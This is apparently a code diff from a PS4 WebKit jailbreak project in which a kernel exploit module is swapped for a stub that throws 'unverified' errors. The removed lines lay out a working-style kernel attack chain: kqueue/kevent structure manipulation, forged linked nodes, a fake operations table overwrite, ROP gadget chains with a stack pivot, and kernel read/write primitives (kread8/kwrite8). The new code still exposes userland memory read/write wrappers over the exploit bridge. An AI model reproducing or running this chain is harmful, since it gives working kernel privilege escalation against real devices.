@@ -1,188 +1,58 @@
-import { hxBridge } from "./hx_kevent.js";
-
-// Fail closed: never invoke the bridge merely by importing this module.
-let b = null;
-let P = null;
-function requireBridge() {
-  // PS4 WebKit builds without BigInt cannot parse/run this kernel module.
-  // Fail explicitly on capable engines rather than misreporting a kernel PASS.
-  if (typeof BigInt !== "function" || typeof DataView.prototype.setBigUint64 !== "function") {
-    throw new Error("HX_RUNTIME_UNSUPPORTED: BigInt/DataView.setBigUint64 unavailable");
-  }
-  if (!b) { b = hxBridge(); P = b.P; }
-  return b;
+// BLACKDIAMOND V19: parse-safe interface for legacy PS4 WebKit.
+// This facade deliberately does not pretend a kernel primitive exists.
+// The legacy BigInt-dependent experimental implementation is retained separately.
+import { hxBridge, hxBridgeStatus } from "./hx_kevent.js";
+const U32 = 4294967296;
+function word(n) {
+  if (typeof n !== "number" || !Number.isFinite(n) || !Number.isInteger(n) || n < 0 || n >= U32)
+    throw new RangeError("HX_U32_INVALID");
+  return n >>> 0;
 }
-const ka = (rva) => requireBridge().ka(Number(rva));
-
-const GIDENT = 0x31344b5052544f4fn;   
-const MAGIC  = 0x4d4d524f4f544a31n;
-
-const G = { PRAX:21, PRDX:22, PRDI:23, SAVE:18, REST:19, CONT:20,
-            LDRAX:26, ADDRAX:27, STRAXRDX:28, STRDIRAX:29, POPRSP:17,
-            RET0:15, TOUCH:16, SLOT:13 };
-const gad = (i) => {
-  requireBridge();
-  if (!Number.isInteger(i) || i < 0 || i >= P.length || !Number.isFinite(P[i])) {
-    throw new RangeError("HX_GADGET_INDEX_INVALID:" + i);
-  }
-  return ka(P[i]);
-};
-
-function I(v) { v = BigInt(v); return new b.int64(Number(v & 0xffffffffn) >>> 0, Number((v >> 32n) & 0xffffffffn) >>> 0); }
-const pw8 = (a, v) => b.p.write8(I(a), I(v));
-const pw4 = (a, v) => b.p.write4(I(a), v >>> 0);
-const pw2 = (a, v) => b.p.write2(I(a), v & 0xffff);
-const pw1 = (a, v) => b.p.write1(I(a), v & 0xff);
-const pr8 = (a) => { const r = b.p.read8(I(a)); return (BigInt(r.hi >>> 0) << 32n) | BigInt(r.low >>> 0); };
-const pr4 = (a) => b.p.read4(I(a)) >>> 0;
-
-let PAGE = 0n, rootKq = -1;
+export function u64(lo, hi) { return Object.freeze({low: word(lo), hi: word(hi)}); }
+export function add64(a,b) {
+  const x=u64(a.low,a.hi), y=u64(b.low,b.hi), sum=x.low+y.low;
+  return u64(sum>>>0,(x.hi+y.hi+(sum>=U32?1:0))>>>0);
+}
+export function sub64(a,b) {
+  const x=u64(a.low,a.hi), y=u64(b.low,b.hi);
+  return u64((x.low-y.low)>>>0,(x.hi-y.hi-(x.low<y.low?1:0))>>>0);
+}
+export function hex64(x) {
+  const v=u64(x.low,x.hi);
+  return "0x"+v.hi.toString(16).padStart(8,"0")+v.low.toString(16).padStart(8,"0");
+}
+export function int64FromWords(x) {
+  const v=u64(x.low,x.hi);
+  const bridge=hxBridge();
+  return new bridge.int64(v.low,v.hi);
+}
+export function userlandRead8(address) {
+  const bridge=hxBridge();
+  const result=bridge.p.read8(int64FromWords(address));
+  if (!result || typeof result.low!=="number" || typeof result.hi!=="number")
+    throw new Error("HX_READ8_BAD_RESULT");
+  return u64(result.low,result.hi);
+}
+export function userlandWrite8(address,value) {
+  const bridge=hxBridge();
+  bridge.p.write8(int64FromWords(address),int64FromWords(value));
+}
+export function kernelStatus() {
+  const status=hxBridgeStatus();
+  return Object.freeze({bridgeRegistered:status.available,kernelVerified:false,firmware1404Verified:false,stage3Enabled:false});
+}
+function unavailable(stage) {
+  throw new Error("HX_"+stage+"_UNVERIFIED: kernel chain for 14.04 has not been validated");
+}
 export function bindPage(page) {
-  if (typeof page !== "bigint" || page <= 0n || (page & 0xfffn) !== 0n) {
-    throw new TypeError("HX_PAGE_INVALID: expected aligned nonzero bigint address");
-  }
-  PAGE = page;
+  // Validate caller input without claiming a kernel mapping.
+  const v=u64(page.low,page.hi);
+  if (v.low===0 && v.hi===0) throw new RangeError("HX_PAGE_ZERO");
+  if ((v.low & 0xfff)!==0) throw new RangeError("HX_PAGE_UNALIGNED");
+  unavailable("BIND_PAGE");
 }
-function requirePage() {
-  if (PAGE === 0n) throw new Error("HX_PAGE_NOT_BOUND");
-}
-
-function node(off, v1, v2, v3, i10, l11) {
-  pw8(off, v1); pw8(off + 8n, v2); pw8(off + 16n, v3);
-  pw4(off + 24n, i10 >>> 0); pw4(off + 32n, l11 | 0);
-  pw1(off + 36n, 1); pw1(off + 37n, 1);
-}
-function rotKevent(arg1, targetFd, armClAddr, label) {
-  
-  const rc = b.scn("kevent", arg1, targetFd, 0, 72, armClAddr, 12);
-  b.log(label, "rc=" + rc);
-  return rc === 0;
-}
-
-export function stage3(kva) {
-  requireBridge();
-  requirePage();
-  // REVIEW REQUIRED: stage3 below mixes absolute low addresses and PAGE-relative
-  // addresses. Do not execute potentially destructive kernel writes until
-  // the upstream structure layout is verified against the firmware dump.
-  throw new Error("HX_STAGE3_LAYOUT_UNVERIFIED: mixed absolute/PAGE offsets");
-  /* UNVERIFIED LEGACY STAGE3 — deliberately unreachable, retained for audit.
-  pw1(16, 239); pw1(17, 255); pw1(18, 255); pw1(19, 249);       
-  pw8(24, PAGE + 0x200n);
-  pw8(32, PAGE + 0x300n);
-  pw4(0x280, 8);
-  pw8(0x320, PAGE + 0x400n);
-  pw8(0x758, PAGE + 0x800n);
-  pw8(0x808, PAGE + 0x900n);
-  pw4(56, 2);
-  pw8(80, 0n); pw8(88, 0n);
-  pw2(180, 2); pw2(190, 2);
-
-  const cl = b.allocBuf(64);
-  b.zeroBuf(cl);
-  cl.dv.setUint32(0, Number(BigInt(kva) & 0xffffffffn), true);
-  cl.dv.setUint16(8, 0xffee, true);   
-  cl.dv.setUint16(10, 1, true);       
-  cl.dv.setUint32(16, 0, true);       
-  const rc = b.scn("kevent", rootKq, cl.addr, 1, 0, 0, 0);
-  b.log("STAGE3-PLANT", "rc=" + rc);
-  if (rc !== 0) b.fin("stage3 plant failed rc=" + rc);
-
-  const kva2 = pr8(PAGE + 80n);
-  const canary = pr4(PAGE + 56n);
-  const ok = canary === 2 && (kva2 >> 32n) >= 0xffffn;
-  b.log("STAGE3-VERIFY", "kptr=" + b.h16(kva2) + " canary=" + canary + (ok ? " KVA-OK" : " MISMATCH"));
-  if (!ok) b.fin("stage3 verify failed");
-  return kva2;
-  */
-}
-
-export function stage4(kva2, targetFd) {
-  requireBridge();
-  requirePage();
-  const armCl = b.allocBuf(64);
-  
-  node(PAGE + 0xa00n, PAGE + 0xa80n, 0n, 0n, 0, -1);
-  node(PAGE + 0xa80n, 0n, PAGE + 0xb00n, PAGE + 0xa00n, 1, -2);
-  node(PAGE + 0xb00n, 0n, 0n, PAGE + 0xa80n, 0, -3);
-  pw8(PAGE + 80n, PAGE + 0xa00n); pw4(PAGE + 88n, 3);
-  b.zeroBuf(armCl); armCl.dv.setUint8(7, 2);
-  if (!rotKevent(rootKq, targetFd, armCl.addr, "STAGE4-ROT1")) b.fin("rotate1 failed");
-
-  
-  node(PAGE + 0x900n, PAGE + 0xc00n, PAGE + 0xd00n, ka(P[G.SLOT]) - 8n, 0, -1);
-  node(PAGE + 0xc00n, 0n, 0n, PAGE + 0x900n, 1, -2);
-  node(PAGE + 0xd00n, 0n, 0n, 0n, 0, -3);
-  pw8(PAGE + 80n, PAGE + 0x900n); pw4(PAGE + 88n, 3);
-  b.zeroBuf(armCl); armCl.dv.setUint8(7, 3);
-  if (!rotKevent(rootKq, targetFd, armCl.addr, "STAGE4-ROT2")) b.fin("rotate2 failed");
-
-  const gparent = pr8(PAGE + 0xc00n);
-  b.log("STAGE4-GPARENT", "kptr=" + b.h16(gparent));
-  pw8(PAGE + 0xc00n, 0n);
-  pw8(PAGE + 0xc08n, gad(G.RET0));
-  pw8(PAGE + 0xc10n, gad(G.RET0));
-  pw8(PAGE + 0xc18n, gad(G.RET0));
-  pw8(PAGE + 0xc20n, gad(G.TOUCH));
-  const ok = pr8(PAGE + 0xc00n) === 0n && pr8(PAGE + 0xc08n) === gad(G.RET0) && pr8(PAGE + 0xc20n) === gad(G.TOUCH);
-  b.log("STAGE4-FAKEOPS", ok ? "OK" : "READBACK-FAIL");
-  if (!ok) b.fin("fakeOps readback failed");
-}
-
-export function armRootKq() {
-  requireBridge();
-  requirePage();
-  rootKq = b.scn("kqueue");
-  if (rootKq < 0) b.fin("root kqueue failed");
-  const cl = b.allocBuf(64);
-  b.zeroBuf(cl);
-  cl.dv.setBigUint64(0, GIDENT, true);
-  cl.dv.setUint16(8, 0xffe9, true);   
-  cl.dv.setUint16(10, 1, true);       
-  const rc = b.scn("kevent", rootKq, cl.addr, 1, 0, 0, 0);
-  if (rc !== 0) b.fin("root kevent arm failed rc=" + rc);
-  b.log("ARM", "rootKq=" + rootKq + " rc=" + rc);
-  return rootKq;
-}
-
-function c8(idx, val) { pw8(PAGE + 0x1000n + BigInt(idx) * 8n, val); return idx + 1; }
-function kb0c(idx) { idx = c8(idx, gad(G.PRDI)); idx = c8(idx, PAGE + 0x1700n); idx = c8(idx, gad(G.SAVE)); return idx; }
-function kb1c(idx) {
-  idx = c8(idx, gad(G.PRAX)); idx = c8(idx, MAGIC);
-  idx = c8(idx, gad(G.PRDI)); idx = c8(idx, PAGE + 0x1680n); idx = c8(idx, gad(G.STRDIRAX)); idx = c8(idx, 0);
-  idx = c8(idx, gad(G.PRAX)); idx = c8(idx, PAGE + 0x1700n + 16n); idx = c8(idx, gad(G.LDRAX)); idx = c8(idx, 0);
-  idx = c8(idx, gad(G.PRDX)); idx = c8(idx, -120n); idx = c8(idx, gad(G.ADDRAX)); idx = c8(idx, 0);
-  idx = c8(idx, gad(G.PRDI)); idx = c8(idx, PAGE + 0x1700n + 8n); idx = c8(idx, gad(G.STRDIRAX)); idx = c8(idx, 0);
-  idx = c8(idx, gad(G.PRAX)); idx = c8(idx, gad(G.CONT));
-  idx = c8(idx, gad(G.PRDI)); idx = c8(idx, PAGE + 0x1700n); idx = c8(idx, gad(G.STRDIRAX)); idx = c8(idx, 0);
-  idx = c8(idx, gad(G.PRDI)); idx = c8(idx, PAGE + 0x1700n); idx = c8(idx, gad(G.REST)); return idx;
-}
-function kgo() {
-  pw8(PAGE + 0x1680n, 0n);
-  const cl = b.allocBuf(64);
-  b.zeroBuf(cl);
-  cl.dv.setBigUint64(0, GIDENT, true);
-  cl.dv.setUint16(8, 0xffe9, true);
-  cl.dv.setUint16(10, 1, true);
-  cl.dv.setBigUint64(32, gad(G.POPRSP), true);
-  cl.dv.setBigUint64(40, PAGE + 0x1000n, true);
-  const rc = b.scn("kevent", rootKq, cl.addr, 2, 0, 0, 0);
-  const ok = pr8(PAGE + 0x1680n) === MAGIC;
-  b.log("KGO", "rc=" + rc + " marker=" + (ok ? "OK" : "MISS"));
-  return ok;
-}
-export function kread8(kaddr) {
-  let i = kb0c(0);
-  i = c8(i, gad(G.PRAX)); i = c8(i, kaddr); i = c8(i, gad(G.LDRAX)); i = c8(i, 0);
-  i = c8(i, gad(G.PRDI)); i = c8(i, PAGE + 0x1600n); i = c8(i, gad(G.STRDIRAX)); i = c8(i, 0);
-  kb1c(i);
-  if (!kgo()) b.fin("kread marker miss @ " + b.h16(kaddr));
-  return pr8(PAGE + 0x1600n);
-}
-export function kwrite8(kaddr, val) {
-  let i = kb0c(0);
-  i = c8(i, gad(G.PRAX)); i = c8(i, kaddr);
-  i = c8(i, gad(G.PRDX)); i = c8(i, val); i = c8(i, gad(G.STRAXRDX)); i = c8(i, 0);
-  kb1c(i);
-  if (!kgo()) b.fin("kwrite marker miss @ " + b.h16(kaddr));
-}
+export function stage3(){ unavailable("STAGE3_LAYOUT"); }
+export function stage4(){ unavailable("STAGE4_LAYOUT"); }
+export function armRootKq(){ unavailable("ROOT_KQUEUE"); }
+export function kread8(){ unavailable("KREAD8"); }
+export function kwrite8(){ unavailable("KWRITE8"); }
